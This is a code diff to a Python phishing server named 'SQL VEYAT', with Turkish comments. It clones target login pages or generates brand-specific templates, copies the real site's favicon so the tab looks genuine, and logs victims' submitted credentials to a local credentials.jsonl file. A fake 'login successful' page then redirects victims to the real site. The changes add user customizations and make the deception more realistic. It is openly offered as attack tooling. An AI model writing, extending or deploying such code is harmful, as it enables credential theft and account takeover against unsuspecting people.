@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-SQL VEYAT — Phishing sunucusu v3 (V1.800.0)
+SQL VEYAT — Phishing sunucusu v3
 =============================================
 İki mod:
   1. GÖMÜLÜ  — kendi HTML şablonumuz (SPA siteler için, çevrimdışı çalışır)
@@ -30,10 +30,31 @@ try:
 except ImportError:
     requests = None
 
+import phishing_sablon
+
 LOG_DIR = os.path.join(os.path.expanduser("~"), ".config", "sql_veyat")
 KAYIT_DOSYASI = os.path.join(LOG_DIR, "credentials.jsonl")
+AYAR_DOSYASI = os.path.join(os.path.dirname(os.path.abspath(__file__)), ".phishing_ayar.json")
 VARSAYILAN_PORT = 8080
 UA = {"User-Agent": "Mozilla/5.0 (Linux; Android 16) SQLVEYAT/1.700"}
+
+
+def ayar_yukle():
+    """Kayıtlı phishing özelleştirmelerini oku."""
+    try:
+        with open(AYAR_DOSYASI, encoding="utf-8") as f:
+            return json.load(f)
+    except Exception:
+        return {}
+
+
+def ayar_kaydet(ayar):
+    try:
+        with open(AYAR_DOSYASI, "w", encoding="utf-8") as f:
+            json.dump(ayar, f, ensure_ascii=False, indent=2)
+        return True
+    except Exception:
+        return False
 
 SAYFA = """<!DOCTYPE html>
 <html lang="tr"><head><meta charset="utf-8">
@@ -66,11 +87,18 @@ SAYFA = """<!DOCTYPE html>
 TESEKKUR = """<!DOCTYPE html><html lang="tr"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>Yönlendiriliyor...</title>
-<style>body{{font-family:sans-serif;display:flex;align-items:center;
-justify-content:center;height:100vh;color:#555}}</style></head>
-<body><p>Giriş başarılı, yönlendiriliyorsunuz...</p>
-<script>setTimeout(function(){{location.href={hedef};}},1200);</script>
-</body></html>
+<style>body{{font-family:-apple-system,Roboto,sans-serif;display:flex;flex-direction:column;
+align-items:center;justify-content:center;height:100vh;color:#555;gap:14px}}
+.sp{{width:34px;height:34px;border:3px solid #ddd;border-top-color:#0095f6;
+border-radius:50%;animation:d .8s linear infinite}}@keyframes d{{to{{transform:rotate(360deg)}}}}
+a{{color:#0095f6;text-decoration:none;font-weight:600}}</style></head>
+<body><div class="sp"></div><p>Giriş başarılı, yönlendiriliyorsunuz...</p>
+<a id="l" href="#">Devam etmek için dokunun</a>
+<script>
+var h={hedef};
+document.getElementById('l').href=h;
+setTimeout(function(){{location.replace(h);}},1200);
+</script></body></html>
 """
 
 TOPLAYICI_JS = """
@@ -198,6 +226,12 @@ def klon_al(url):
 
     if len(sayfa) < 3000:
         return None
+
+    # V2.200.0: gerçek favicon'u yakala → sekme ikonu orijinal görünür
+    m = re.search(r'<link[^>]+rel=["\'](?:shortcut )?icon["\'][^>]+href=["\']([^"\']+)',
+                  sayfa, re.I)
+    if m:
+        Yakalayici.ayar.setdefault("favicon", urljoin(taban, m.group(1)))
 
     # V2.100.0: Varlık isteklerini orijinal siteye yönlendirmek için tabanı sakla
     Yakalayici.klon_taban = taban
@@ -401,6 +435,7 @@ class Yakalayici(BaseHTTPRequestHandler):
     yonlendirme = "https://example.com"
     klon = None
     klon_taban = ""      # varlık isteklerini orijinal siteye yönlendirmek için
+    ayar = {}            # V2.200.0: kullanıcı phishing özelleştirmeleri
     yakalanan = []
     ziyaretler = []
     cihazlar = []
@@ -472,7 +507,9 @@ class Yakalayici(BaseHTTPRequestHandler):
         if self.klon:
             self._gonder(self._enjekte(self.klon))
         else:
-            self._gonder(self._enjekte(SAYFA.format(marka=html.escape(self.marka))))
+            # V2.200.0: düz iskelet yerine markaya özel gerçekçi şablon
+            self._gonder(self._enjekte(
+                phishing_sablon.sayfa_uret(self.marka, Yakalayici.ayar)))
 
     def do_POST(self):
         uzunluk = int(self.headers.get("Content-Length", 0) or 0)
@@ -563,14 +600,16 @@ def bos_port(tercih=VARSAYILAN_PORT, deneme=20):
     raise OSError(f"{tercih}-{tercih + deneme} aralığında boş port yok")
 
 
-def baslat(marka, yonlendirme, port=VARSAYILAN_PORT, klon_url=None):
+def baslat(marka, yonlendirme, port=VARSAYILAN_PORT, klon_url=None, ayar=None):
     """Sunucuyu başlat. (sunucu, thread, url, klon_var) döndürür.
 
     Port doluysa otomatik boş port seçilir; gerçek port `sunucu.server_address`
     üzerinden okunur (çağıran taraf tüneli doğru porta bağlar).
+    `ayar`: V2.200.0 kullanıcı özelleştirmeleri (başlık, buton, renk...).
     """
     Yakalayici.marka = marka
     Yakalayici.yonlendirme = yonlendirme
+    Yakalayici.ayar = dict(ayar or {})
     Yakalayici.klon = klon_al(klon_url) if klon_url else None
     try:
         sunucu = ThreadingHTTPServer(("0.0.0.0", port), Yakalayici)
